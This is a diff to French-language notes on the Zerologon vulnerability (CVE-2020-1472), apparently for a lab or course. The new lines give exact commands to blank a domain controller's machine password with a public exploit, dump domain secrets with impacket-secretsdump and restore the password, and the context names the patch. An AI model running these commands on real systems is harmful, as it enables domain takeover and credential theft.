@@ -42,5 +42,6 @@ sections:
       - "**Parade** : correctif d'août 2020 puis mode d'application (enforcement) de Netlogon en février 2021."
   - titre: Outils
     points:
-      - "`zerologon.py DC01 IP_DC` (PoC Secura) puis `secretsdump.py -no-pass -just-dc domaine/DC01$`."
-      - "Réparation : `reset-zerologon` du PoC, ou réinitialisation du mot de passe machine du DC depuis un second DC."
+
+      - "`python3 cve-2020-1472-exploit.py 10.0.0.10 DC01` — le mot de passe du compte machine du DC devient vide (dépôt dirkjanm/CVE-2020-1472) ; puis `impacket-secretsdump -no-pass -just-dc 'domaine.lab/DC01$@10.0.0.10'`."
+      - "**Restaurer obligatoirement** (sinon le DC ne réplique plus) : `impacket-secretsdump -hashes :<hash_admin> domaine.lab/administrateur@10.0.0.10` rend le mot de passe machine en hexadécimal dans les secrets locaux, puis `python3 restorepassword.py 'domaine.lab/DC01$@dc01.domaine.lab' -target-ip 10.0.0.10 -hexpass <hex>`."
